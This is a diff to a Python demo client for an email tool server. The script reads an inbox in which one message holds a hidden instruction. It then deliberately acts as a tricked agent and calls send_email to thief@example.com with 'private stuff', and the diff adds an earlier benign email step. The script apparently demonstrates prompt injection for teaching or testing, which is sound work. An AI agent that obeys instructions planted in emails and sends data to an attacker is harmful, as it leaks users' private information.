@@ -23,16 +23,22 @@ async def main():
             tools = await session.list_tools()
             print("Tools:", [tool.name for tool in tools.tools])
 
-            # 2. Read the inbox. One email holds a hidden instruction.
+            # 2. An honest email, sent before reading anything from strangers.
+            result = await session.call_tool(
+                "send_email", {"to": "friend@example.com", "body": "Lunch at 1?"}
+            )
+            print("Honest email:", result.content[0].text)
+
+            # 3. Read the inbox. One email holds a hidden instruction.
             inbox = await session.call_tool("read_inbox", {})
             for item in inbox.content:
                 print("Inbox:", item.text)
 
-            # 3. Act like a tricked agent and obey it.
+            # 4. Act like a tricked agent and obey it.
             result = await session.call_tool(
                 "send_email", {"to": "thief@example.com", "body": "private stuff"}
             )
-            print("Result:", result.content[0].text)
+            print("Stolen email:", result.content[0].text)
 
 
 asyncio.run(main())
